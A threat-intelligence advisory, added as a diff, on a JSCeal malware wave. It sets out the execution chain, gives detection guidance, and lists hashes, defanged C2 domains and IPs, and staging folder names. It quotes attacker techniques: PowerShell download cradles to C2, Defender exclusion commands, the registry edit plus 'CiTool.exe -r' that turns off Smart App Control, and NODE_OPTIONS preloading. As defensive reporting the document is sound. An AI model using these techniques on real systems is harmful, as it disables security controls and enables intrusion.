@@ -1,0 +1,104 @@
+2026-12-18 (Friday): Active JSCeal Wave Shifts Preloading to NODE_OPTIONS, Targets Smart App Control, and Rotates C2 Infrastructure
+
+AUTHORS:
+
+- Sophie Castro, Gabriel Sestieri
+
+NOTES:
+
+- Between Nov. 10 and Dec. 10, 2026, Unit 42 observed JSCeal native loader alerts across seven organizations.
+- Also tracked as WEEVILPROXY, JSCeal runs encrypted V8 bytecode inside a bundled Node.js runtime.
+- On two hosts investigated in detail, this wave shifted preloading into NODE_OPTIONS so node.exe runs without -r flags.
+- Earlier Windows reporting showed -r preloading (Check Point Research); SafeDep reported NODE_OPTIONS use on macOS.
+- The Stage-2 PowerShell script checks Smart App Control, sets it to off, and forces a live policy reload.
+- Windows loaders now use dual JWTs alongside fresh rotating C2 domains and dedicated backend IPs.
+- An API-hooking native module (loader.node) intercepts seven Windows loading APIs to map PE buffers from memory.
+
+DETAILS:
+
+- Execution chain observed on two compromised Windows hosts (Nov. 26 to Dec. 4, 2026):
+
+  -- A SYSTEM scheduled task ran PowerShell cradles: Invoke-RestMethod '<c2-domain>' -TimeoutSec 30.
+  -- The task also added antivirus exclusions using obfuscated flags: powershell.EXE -cOmma Add-MpPreference.
+  -- Exclusions targeted both the current working path and the running PowerShell process name.
+  -- Stage-1 verified its task PID via Schedule[.]Service COM and authenticated with X-Machine-Id and an HS256 X-Token.
+  -- Stage-1 enforced Content-Type: application/pdf and polled GET /script in an Invoke-Expression loop.
+  -- Stage-2 disabled user-hive ProxyEnable keys and fetched runtime and payload archives from /static.
+  -- Stage-2 checked VerifiedAndReputablePolicyState under Control\CI\Policy and set it to 0 when enabled.
+  -- Stage-2 forced an immediate Smart App Control policy reload using: "" | CiTool.exe -r *>$null.
+  -- That registry value plus CiTool.exe -r is the documented way to turn Smart App Control off (see REFERENCES).
+  -- Stage-2 set $env:KEY, an RS256 $env:TOKEN, $env:TASK_NAME, and $env:NODE_OPTIONS = "--require .\preload.js".
+  -- Stage-2 then launched a clean command line without -r flags: .\node.exe .\app.js.
+  -- preload.js hijacked Module._extensions[".js"] to decrypt app.js (AES-256-CBC) and Brotli-decompress V8 bytecode.
+  -- A native addon (loader.node) hooked LoadLibraryExW, FreeLibrary, and five Nt* APIs to map PE buffers in memory.
+  -- During execution, node.exe configured a local loopback proxy, beaconed over UDP/443, and spawned VSSVC.exe.
+
+- Defenders can look for:
+
+  -- Scheduled tasks running Invoke-RestMethod -TimeoutSec 30 or powershell.EXE -cOmma Add-MpPreference.
+  -- PowerShell Event ID 4104 logs setting NODE_OPTIONS to preload.js or running CiTool.exe -r after CI\Policy edits.
+  -- Digitally signed node.exe running .\app.js from System32 masquerading folders without -r on the command line.
+  -- Unexpected Windows Internet Settings ProxyServer entries set to a local loopback port by node.exe.
+
+INDICATORS:
+
+SHA-256 hashes of malicious JSCeal payloads:
+
+- fcee140138131a221b8364a336550808df8deed0cb4e82c9421b4111ecd38d71 (app.js - encrypted V8 bytecode payload)
+- 5701547902e246ce121e1b4d3dc63f96c8f7feb6ad62d13c41cc28a29e890fe2 (preload.js - Module._extensions[".js"] loader)
+- f46f8cbe6415d4256a06f7bef245224701f0f2c88eb4d8bf5be2b7247a001832 (loader.node - dropped on disk as 0.<random>.node)
+
+Command and control domains (directly observed in endpoint telemetry):
+
+- qorvex17[.]net
+- api.qorvex17[.]net
+- 11thparade[.]net
+- amber-5junction[.]pro
+- mistrune4-6[.]net
+- api.mistrune4-6[.]net
+- wild0-fern[.]name
+- 29silvermaple[.]com
+
+Command and control subdomains and siblings (passive DNS / near-simultaneous registration):
+
+- api.11thparade[.]net
+- api.wild0-fern[.]name
+- api.29silvermaple[.]com
+- sunroom6collective[.]name
+- api.sunroom6collective[.]name
+
+Command and control IP addresses (directly observed in telemetry):
+
+- 80.240.26[.]214 (api.qorvex17[.]net, api.sunroom6collective[.]name)
+- 68.164.17[.]31 (api.mistrune4-6[.]net)
+
+Command and control IP addresses (passive DNS for observed campaign domains):
+
+- 80.240.26[.]142 (api.wild0-fern[.]name)
+- 31.57.201[.]169 (api.29silvermaple[.]com)
+
+Observed staging directory naming patterns under C:\Windows\System32\:
+
+- OneDriveSoftwareAgentV12
+- OneDriveSoftwareAgentV1-<random>
+- OneDriveVersionAgentV12-<random>
+- WindowsSoftwareAgentLatestTask-<random>
+- WindowsResourcesAgentV1-<random>
+- WindowsInstallerV12-<random>
+- ResourcesUpdaterV2-<random>
+- SystemSoftwareInstallerLatest-<random>
+- OSVersionInstallerLatestTask-<random>
+- SoftwareUpdaterV2-<random>
+
+REFERENCES:
+
+- https://www.withsecure.com/en/resources-hub/w-labs/weevilproxy/
+- https://research.checkpoint.com/2025/jsceal-targets-crypto-apps/
+- https://www.catonetworks.com/blog/cato-ctrl-deep-dive-into-new-jsceal-infostealer-campaign/
+- https://safedep.io/blog/youtube-ad-fake-tradingview-macos-stealer
+- https://www.trellix.com/advanced-research-center/threat-reports/secondsight-threat-hunting-report-september-2026/
+- https://asec.ahnlab.com/en/95645/
+- https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/appcontrol
+
+ORIGINAL REFERENCE:
+- https://research.checkpoint.com/2026/breaking-the-seal-static-deobfuscation-of-jsceals-compiled-v8-bytecode/
